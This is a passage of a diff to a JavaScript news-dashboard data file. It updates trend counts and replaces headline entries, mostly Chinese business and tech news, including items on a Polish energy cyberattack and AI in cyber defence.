        2,
        2,
        3,
-       4
+       4,
+       5
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -15163,9 +15442,10 @@ window.DATA = {
        3,
        3,
        4,
-       5
+       5,
+       6
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -15222,9 +15502,10 @@ window.DATA = {
        4,
        4,
        5,
-       6
+       6,
+       7
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -15282,9 +15563,10 @@ window.DATA = {
        5,
        5,
        6,
-       7
+       7,
+       8
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -15344,9 +15626,10 @@ window.DATA = {
        6,
        6,
        7,
-       8
+       8,
+       9
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -15404,9 +15687,10 @@ window.DATA = {
        7,
        7,
        8,
-       9
+       9,
+       10
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -15458,16 +15742,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       1,
        4,
        6,
        8,
        8,
        8,
        9,
-       10
+       10,
+       11
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -15519,16 +15803,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       2,
        5,
        7,
        9,
        9,
        9,
        10,
-       11
+       11,
+       12
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -15580,77 +15864,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       3,
        6,
        8,
        10,
        10,
        10,
        11,
-       12
-      ],
-      "observations": 9,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 7
-     }
-    },
-    {
-     "title": "Polish energy giants hit by cyberattacks disrupting gas station sales",
-     "url": "https://www.bleepingcomputer.com/news/security/polish-energy-giants-hit-by-cyberattacks-disrupting-gas-station-sales",
-     "time": "12-19 04:12",
-     "ts": 1797624729,
-     "summary": "Two major Polish energy firms, Orlen and Tauron, have been hit by cyberattacks that disrupted operations and may have compromised data. [...]",
-     "source": "BleepingComputer",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "18a12f0638ee",
-     "keywords_zh": [
-      "网络安全"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:18a12f0638ee",
-     "cluster_size": 1,
-     "sources": [
-      "BleepingComputer"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "BleepingComputer",
-       "title": "Polish energy giants hit by cyberattacks disrupting gas station sales",
-       "url": "https://www.bleepingcomputer.com/news/security/polish-energy-giants-hit-by-cyberattacks-disrupting-gas-station-sales"
-      }
-     ],
-     "trajectory": {
-      "label": "steady",
-      "points": [
-       4,
-       7,
-       9,
-       11,
-       11,
-       11,
        12,
        13
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -15702,16 +15925,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       6,
        9,
        11,
        13,
        13,
        13,
        14,
+       14,
        14
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -15763,16 +15986,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       7,
        10,
        12,
        14,
        14,
        14,
        15,
+       15,
        15
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -15824,16 +16047,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       8,
        11,
        13,
        15,
        15,
        15,
        16,
+       16,
        16
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -15885,16 +16108,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       10,
        13,
        15,
        16,
        16,
        16,
        17,
+       17,
        17
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -15946,16 +16169,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       11,
        14,
        16,
        17,
        17,
        17,
        18,
+       18,
        18
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -16007,16 +16230,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       12,
        15,
        17,
        18,
        18,
        18,
        19,
+       19,
        19
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -16069,16 +16292,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       13,
        16,
        18,
        19,
        19,
        19,
        20,
+       20,
        20
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -16130,16 +16353,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       14,
        17,
        19,
        20,
        20,
        20,
        21,
+       21,
        21
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -16192,16 +16415,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       15,
        18,
        20,
        21,
        21,
        21,
        22,
+       22,
        22
       ],
-      "observations": 23,
+      "observations": 24,
       "first_seen": 1795503708
      },
      "resonance": {
@@ -16262,7 +16485,7 @@ window.DATA = {
        23,
        23
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -16323,7 +16546,7 @@ window.DATA = {
        24,
        24
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -16384,7 +16607,7 @@ window.DATA = {
        25,
        25
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797416140
      },
      "resonance": {
@@ -16408,25 +16631,25 @@ window.DATA = {
    "total": 18,
    "items": [
     {
-     "title": "栗上洗碗机：28厘米的天花板？",
-     "url": "https://www.huxiu.com/article/4915212.html",
-     "time": "12-21 10:25",
-     "ts": 1797819917,
-     "summary": "本文来自微信公众号： 苏肆观澜 ，作者：肆意一个行业三十年渗透率停在个位数，原因往往不在需求侧，而在供给侧的题目设定。今年双11期间，一篇媒体报道提到一位香港用户。她在三平方米的厨房里第一次用上洗碗机，机身宽28厘米，刚好卡进水槽旁的缝隙。这样的缝隙在中国厨房里大量存在。橱柜与水槽之间、冰箱与墙之间、台面尽头的角落，随处可见。长期以来，主流厂商的产品定义围绕嵌入式和装修前置展开，这些空间没有被系统测量。栗上把R1的宽度定在28厘米，切的正是这条缝。据公司口径，R1上市180天",
-     "source": "虎嗅",
+     "title": "欧洲独立站接DSA合规后，Meta投放CPA从19欧涨到34欧正常吗？",
+     "url": "https://www.baijing.cn/question/639572",
+     "time": "12-21 13:44",
+     "ts": 1797831854,
+     "summary": "6人团队做德国和法国站的独立站，主卖户外露营装备，月投放预算约1.2万欧。上个月按DSA要求完成广告透明度与举报入口改造后，Meta渠道CPA从19欧涨到34欧，转化率从2.1%掉到1.4%。已试过换素材、缩窄受众、把预算往Google Shopping挪，效果都不明显。想确认这波涨幅是合规改造导致的普遍现象，还是投放结构本身出了问题？判断该继续扛成本还是先砍Meta预算，标准是什么？",
+     "source": "白鲸出海",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "92c6320a981f",
+     "id": "717ea263ca36",
      "keywords_zh": [
-      "科技 / 互联网"
+      "谷歌"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:92c6320a981f",
+     "topic_id": "story:717ea263ca36",
      "cluster_size": 1,
      "sources": [
-      "虎嗅"
+      "白鲸出海"
      ],
      "languages": [
       "zh"
@@ -16436,9 +16659,9 @@ window.DATA = {
      ],
      "cluster_urls": [
       {
-       "source": "虎嗅",
-       "title": "栗上洗碗机：28厘米的天花板？",
-       "url": "https://www.huxiu.com/article/4915212.html"
+       "source": "白鲸出海",
+       "title": "欧洲独立站接DSA合规后，Meta投放CPA从19欧涨到34欧正常吗？",
+       "url": "https://www.baijing.cn/question/639572"
       }
      ],
      "trajectory": {
@@ -16447,7 +16670,7 @@ window.DATA = {
        1
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -16462,23 +16685,25 @@ window.DATA = {
      }
     },
     {
-     "title": "我和AI亲密相处的这一年",
-     "url": "https://www.huxiu.com/article/4915214.html",
-     "time": "12-21 10:23",
-     "ts": 1797819808,
-     "summary": "本文来自微信公众号： 塔拉庄园2041 ，作者：Ms. X今年算是我来巴西生活的第三个完整年头。和以往不一样，AI开始深入介入我的生活里。而我就像一个等级观念顽固的人类贵族，在它们出错时轻蔑又不耐烦，过于殷勤时又刻薄的划出一条线——回答我的问题就好，不要试图引导我。这一点上，Claude比ChatGPT克制，有问必答，但也只回答问的部分，语气很冷静（冷淡）。所以我一直习惯用ChatGPT。呵，人性，你们了解得还是太少。距离2022年11月30日OpenAI正式对外发布Chat",
+     "title": "华尔街激辩“芯片美元”",
+     "url": "https://www.huxiu.com/article/4915277.html",
+     "time": "12-21 13:42",
+     "ts": 1797831767,
+     "summary": "本文来自微信公众号： 财联社 ，作者：潇湘时值年末，华尔街已开始将2026年美元出人意料的强势归因于美国在人工智能竞赛中的主导地位——换言之，过去几个月业内热议的“芯片美元”这一概念。目前，全球最先进的AI芯片在美国设计，主要在韩国、中国台湾等地生产，并以美元计价销售，而由于美国处于全球AI浪潮的核心，这些亚洲芯片出口积累的巨额资金又会大量重新回流至美国科技股、初创企业以及数据中心建设项目。这些美元在全球经济中的循环流动，催生了“芯片美元”的概念。这一术语由德意志银行外汇策略",
      "source": "虎嗅",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "3e3ae21487bf",
+     "id": "ff5e5acd96a2",
      "keywords_zh": [
       "人工智能",
-      "产品发布"
+      "数据中心"
      ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "topic:1495d3aef045",
+     "event_type": "",
+     "related_assets": [
+      "中际旭创"
+     ],
+     "relevance_score": 3,
+     "topic_id": "story:ff5e5acd96a2",
      "cluster_size": 1,
      "sources": [
       "虎嗅"
@@ -16492,21 +16717,518 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "虎嗅",
-       "title": "我和AI亲密相处的这一年",
-       "url": "https://www.huxiu.com/article/4915214.html"
+       "title": "华尔街激辩“芯片美元”",
+       "url": "https://www.huxiu.com/article/4915277.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       2
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "李斌的半台车，过期的核桃露",
+     "url": "https://www.huxiu.com/article/4915275.html",
+     "time": "12-21 13:36",
+     "ts": 1797831399,
+     "summary": "本文来自微信公众号： 奇帆商业 ，编辑：陆垚，制图：奇帆商业，作者：钱喆“算不成钱都是耍流氓”。11月25日，在蔚来创新科技日的媒体沟通会上，谈及如何核算换电站的投资回报时，蔚来CEO李斌这样说道。按照李斌的想法，新疆赛里木湖的一座换电站，哪怕只能帮助数千公里之外的上海多卖半台车，这笔账也算有了回报。无论是不是不想当老板口中的“流氓”，蔚来精打细算的本事却并没能照顾到车主的胃。12月19日，就在NIO Day最后一次彩排结束后不久，新浪科技报道在武汉举办的蔚来全球车友家宴上，",
+     "source": "虎嗅",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "c917434c5c72",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:c917434c5c72",
+     "cluster_size": 1,
+     "sources": [
+      "虎嗅"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "虎嗅",
+       "title": "李斌的半台车，过期的核桃露",
+       "url": "https://www.huxiu.com/article/4915275.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       3
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "论化债需要的宏观环境",
+     "url": "https://www.huxiu.com/article/4915274.html",
+     "time": "12-21 13:32",
+     "ts": 1797831132,
+     "summary": "本文来自微信公众号： 存量规划前沿 ，作者：赵燕菁Economic and Debt·经济债务论化债需要的宏观环境赵燕菁INTRODUCTION当气候变冷的时候，要想阻止植物的凋零几乎是不可能的。经济同样如此。本文用一个简单的会计模型说明两点：其一，在宏观经济衰退的周期里，债务问题不可能被真正解决；其二，微观经济主体债务的化解，只有在适宜的宏观经济环境下才有可能。本文也将给出“宏观经济环境”的定义，以及化债所需要的宏观条件[1]。正文约4000字·阅读需10分钟01Accou",
+     "source": "虎嗅",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "398a53a20712",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:398a53a20712",
+     "cluster_size": 1,
+     "sources": [
+      "虎嗅"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "虎嗅",
+       "title": "论化债需要的宏观环境",
+       "url": "https://www.huxiu.com/article/4915274.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       4
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "本土药企，坐上买方席",
+     "url": "https://www.huxiu.com/article/4915272.html",
+     "time": "12-21 13:29",
+     "ts": 1797830950,
+     "summary": "本文来自微信公众号： 同写意Biotech ，作者：写意君12月21日，信达生物宣布全资收购苏州浦合医药科技有限公司（以下简称“浦合医药”），交易对价包括15亿元现金，以及未来与对外授权收入相关的潜在有条件付款。此次收购涉及RAS、PRMT5、MAT2A、STAT6等多个前沿靶点，信达将获得浦合医药的早期研发管线、小分子技术平台及核心研发团队。其中，RAS分子胶抑制剂PH033即将递交IND，PRMT5抑制剂PH020已进入全球I期临床。这笔交易的另一层意义在于，中国创新药产",
+     "source": "虎嗅",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "c6b642b44540",
+     "keywords_zh": [
+      "创新药",
+      "并购"
+     ],
+     "event_type": "并购",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "topic:73bf9586cf84",
+     "cluster_size": 1,
+     "sources": [
+      "虎嗅"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "虎嗅",
+       "title": "本土药企，坐上买方席",
+       "url": "https://www.huxiu.com/article/4915272.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       5
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "SuperDial, which offers AI voice agents to automate communications between healthcare providers and insurers, raised a $38.5M Series B led by N47 (Will Maddox/Axios)",
+     "url": "https://www.techmeme.com/261221/p2",
+     "time": "12-21 13:25",
+     "ts": 1797830701,
+     "summary": "Will Maddox / Axios: SuperDial, which offers AI voice agents to automate communications between healthcare providers and insurers, raised a $38.5M Series B led by N47&nbsp; &mdash;&nbsp; SuperDial raised $38.5 million in Series B funding to",
+     "source": "Techmeme",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "2d9f9b750756",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:2d9f9b750756",
+     "cluster_size": 1,
+     "sources": [
+      "Techmeme"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Techmeme",
+       "title": "SuperDial, which offers AI voice agents to automate communications between healthcare providers and insurers, raised a $38.5M Series B led by N47 (Will Maddox/Axios)",
+       "url": "https://www.techmeme.com/261221/p2"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       6
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "沙特阿联酋上线AI客服多语言，素材本地化为何转化差？",
+     "url": "https://www.baijing.cn/question/639571",
+     "time": "12-21 13:20",
+     "ts": 1797830457,
+     "summary": "我们在沙特和阿联酋做电商SaaS，团队18人，刚上线AI客服多语言模块，月预算约3万美元。用Intercom和自研NLP，英语、阿拉伯语都接了，但阿语素材转化率只有英语的1/3，沙特用户对客服话术里的宗教问候和方言表达反馈冷淡。试过改文案、加本地顾问审核，还是卡在素材本地化颗粒度上，不知道是该重做阿语话术库还是先按城市做AB测试。判断标准该怎么定？",
+     "source": "白鲸出海",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "0e1d3b5a39c2",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:0e1d3b5a39c2",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "沙特阿联酋上线AI客服多语言，素材本地化为何转化差？",
+       "url": "https://www.baijing.cn/question/639571"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       7
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "告别“大黑边”：小米米家 App 苹果 iOS 端推 11.11.201 版本升级，适配 iPhone Duo 及液态玻璃",
+     "url": "https://www.ithome.com/1/044/994.htm",
+     "time": "12-21 13:19",
+     "ts": 1797830398,
+     "summary": "IT之家 12 月 21 日消息，小米旗下米家 App iOS 版今日发布了最新的 11.11.201 更新，官方更新日志为“修复了一些已知问题”。IT之家实测，最新版米家全面适配了 iPhone Duo，内外屏不再有黑边；外屏的五个功能标签移至屏幕右侧，采用纵向排列，同时引入了液态玻璃设计。",
+     "source": "IT之家",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "83f6b09b0dff",
+     "keywords_zh": [
+      "苹果",
+      "消费电子",
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "topic:fd11f7c3953f",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "告别“大黑边”：小米米家 App 苹果 iOS 端推 11.11.201 版本升级，适配 iPhone Duo 及液态玻璃",
+       "url": "https://www.ithome.com/1/044/994.htm"
       }
      ],
      "trajectory": {
       "label": "rebound",
       "points": [
-       16,
+       7,
+       13,
+       24,
+       22,
+       35,
+       26,
+       18,
+       8
+      ],
+      "observations": 8,
+      "first_seen": 1796400092
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 2,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 7
+     }
+    },
+    {
+     "title": "我好像正在被一份还不错的工作慢慢困住。",
+     "url": "https://www.huxiu.com/article/4915269.html",
+     "time": "12-21 13:09",
+     "ts": 1797829753,
+     "summary": "本文来自微信公众号： 猎聘 ，作者：福塔前几天，和一个很久没见的朋友吃饭。聊到工作，她问我：“你怎么还在这家公司？”我愣了一下，笑着说：“还不错啊，干吗要走？”工资虽然不算特别高，但也超过了身边不少同龄人；领导偶尔让人心烦，但大多数时候还算好说话；同事之间没什么勾心斗角，工作也早就驾轻就熟。最重要的是，公司离家只有半个小时的路程。听完我的描述，朋友一脸羡慕地说：“那你可千万别走，现在这样的工作多难找啊。”我点了点头。可不知道为什么，那天回家的路上，我突然有点难过。因为三年前，",
+     "source": "虎嗅",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "2ae8eaf3963c",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:2ae8eaf3963c",
+     "cluster_size": 1,
+     "sources": [
+      "虎嗅"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "虎嗅",
+       "title": "我好像正在被一份还不错的工作慢慢困住。",
+       "url": "https://www.huxiu.com/article/4915269.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       9
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "多名百万粉丝吃播网红遭禁言，吃播内容被清空",
+     "url": "https://www.ithome.com/1/044/993.htm",
+     "time": "12-21 13:03",
+     "ts": 1797829438,
+     "summary": "IT之家 12 月 21 日消息，据“北京日报”报道，近期抖音等社交媒体平台多位百万级粉丝的吃播网红，账号突遭禁言，账号内的吃播相关短视频也已被清空。其中包括在抖音平台拥有 808 万粉丝的“吴半饱”、拥有 269 万粉丝的“邓炫疯疯”等，其内容多主打“能吃”“大饭量”。据不完全统计，在抖音平台被禁言的账号包括拥有 827 万粉丝的“猪猪七分饱”、808 万粉丝的“吴半饱”、305 万粉丝的“鲨鲨又馋了”、269 万粉丝的邓炫疯疯、255 万粉丝的“爱吃炸鸡的 Terry 波",
+     "source": "IT之家",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "51eeb8d2b704",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:51eeb8d2b704",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "多名百万粉丝吃播网红遭禁言，吃播内容被清空",
+       "url": "https://www.ithome.com/1/044/993.htm"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       10
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "玩家耗时三年打造《荒野大镖客：救赎》高清重制 Mod：4K 材质、动态天气、AI 新增剧情对话",
+     "url": "https://www.ithome.com/1/044/992.htm",
+     "time": "12-21 13:02",
+     "ts": 1797829375,
+     "summary": "IT之家 12 月 21 日消息，经过三年的努力，一名模组开发者宣布，他已经将《荒野大镖客：救赎》这款游戏所采用的 2010 年引擎的潜力发挥到了极致，如今终于可以收工了。网名为 BadassBaboon 的开发者在 Reddit 上宣布，其打造的《Reality Redemption》模组已正式完工，除非今后有玩家发现值得修复的漏洞，否则他将不再更新。IT之家注意到，该模组的 4.3 版本已于当地时间 12 月 18 日发布，大小约为 3.5GB，可免费下载，并配有图形化安",
+     "source": "IT之家",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "fd235675bc3e",
+     "keywords_zh": [
+      "人工智能",
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "topic:1495d3aef045",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "玩家耗时三年打造《荒野大镖客：救赎》高清重制 Mod：4K 材质、动态天气、AI 新增剧情对话",
+       "url": "https://www.ithome.com/1/044/992.htm"
+      }
+     ],
+     "trajectory": {
+      "label": "decay",
+      "points": [
        6,
        4,
        16,
        45,
        5,
        4,
-       2
+       2,
+       11
       ],
       "observations": 24,
       "first_seen": 1785807991
@@ -16521,56 +17243,56 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 22
+      "time_windows": 21
      }
     },
     {
-     "title": "从“重大经营危机”到全链路挖人：“外援”上线即兼五职，这次旺旺真的要变了？",
-     "url": "https://www.huxiu.com/article/4915213.html",
-     "time": "12-21 10:23",
-     "ts": 1797819784,
-     "summary": "本文来自微信公众号： 食品内参 ，作者：不浪费读者时间的，原文标题：《独家｜从“重大经营危机”到全链路挖人：“外援”上线即兼五职，这次旺旺真的要变了？》11月末，旺旺的HR在朋友圈发了一组招聘信息：从研发端的行销企划，到一线的区域销售，再到出海业务，旺旺此次对外放开的，几乎是业务全链路的负责人。不仅如此，内参君独家获悉，原菲仕兰中国专业营养品全国重点客户渠道总监徐进，已在11月中旬正式加入中国旺旺。“两项叠加，充斥着明显的变革信号。也就是说，旺旺这家公司的焦虑与急迫，已不再停",
-     "source": "虎嗅",
+     "title": "Satya Nadella warns AI widens the gap between cyberattackers and defenders, proposing early access to advanced AI for defenders, cheaper cyber models, and more (Felix Ng/Cointelegraph)",
+     "url": "https://www.techmeme.com/261221/p1",
+     "time": "12-21 13:01",
+     "ts": 1797829294,
+     "summary": "Felix Ng / Cointelegraph: Satya Nadella warns AI widens the gap between cyberattackers and defenders, proposing early access to advanced AI for defenders, cheaper cyber models, and more&nbsp; &mdash;&nbsp; Cointelegraph is committed to inde",
+     "source": "Techmeme",
      "agenda_layer": "media",
-     "language": "zh",
-     "id": "9da986b899dd",
+     "language": "en",
+     "id": "d320865bd5fc",
      "keywords_zh": [
-      "科技 / 互联网"
+      "人工智能"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:9da986b899dd",
+     "topic_id": "story:d320865bd5fc",
      "cluster_size": 1,
      "sources": [
-      "虎嗅"
+      "Techmeme"
      ],
      "languages": [
-      "zh"
+      "en"
      ],
      "agenda_layers": [
       "media"
      ],
      "cluster_urls": [
       {
-       "source": "虎嗅",
-       "title": "从“重大经营危机”到全链路挖人：“外援”上线即兼五职，这次旺旺真的要变了？",
-       "url": "https://www.huxiu.com/article/4915213.html"
+       "source": "Techmeme",
+       "title": "Satya Nadella warns AI widens the gap between cyberattackers and defenders, proposing early access to advanced AI for defenders, cheaper cyber models, and more (Felix Ng/Cointelegraph)",
+       "url": "https://www.techmeme.com/261221/p1"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       3
+       12
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
       "source_count": 1,
       "languages": [
-       "zh"
+       "en"
       ],
       "agenda_layers": [
        "media"
@@ -16579,22 +17301,22 @@ window.DATA = {
      }
     },
     {
-     "title": "巴西站达人佣金谈不下来，是继续加钱还是改达人结构？",
-     "url": "https://www.baijing.cn/question/639563",
-     "time": "12-21 10:16",
-     "ts": 1797819398,
-     "summary": "巴西站 TikTok Shop 做美妆个护，起量中，月 GMV 约 60 万雷亚尔。团队只有 3 人：1 个 BD、1 个内容、1 个投放，每周最多能跟进 40 个达人。目前达人佣金普遍要 15%-20%，比我们设的 12% 高出一截，谈成的 30 个达人里只有 9 个出单，单条视频平均产出 380 雷亚尔。试过用样品加阶梯佣金，但 BD 排期已经排到 6 周后，根本来不及逐个回访。现在卡在：是接受更高佣金换头部达人，还是把人力压到腰尾部、用批量寄样跑量？这个取舍该怎么算。",
+     "title": "巴西买量CPA从0.9美元涨到1.6美元，渠道该怎么调？",
+     "url": "https://www.baijing.cn/question/639570",
+     "time": "12-21 12:57",
+     "ts": 1797829058,
+     "summary": "休闲合成手游在巴西起量中，日预算1500美元，主要跑Meta和Google，第三方归因看CPA从0.9美元涨到1.6美元，7日留存反而从28%掉到21%。试过把投放素材换成葡语UGC、加了本地KOL导量，也试过把预算切到TikTok，但TikTok的CPI低到0.35美元，次日留存却只有14%，拉回来的人几乎不付费。现在卡在不知道该按CPA还是按7日ROI来重配渠道预算。这种量级下，你们判断渠道该砍还是该加，看哪个指标做决定？",
      "source": "白鲸出海",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "f542b1c6ff84",
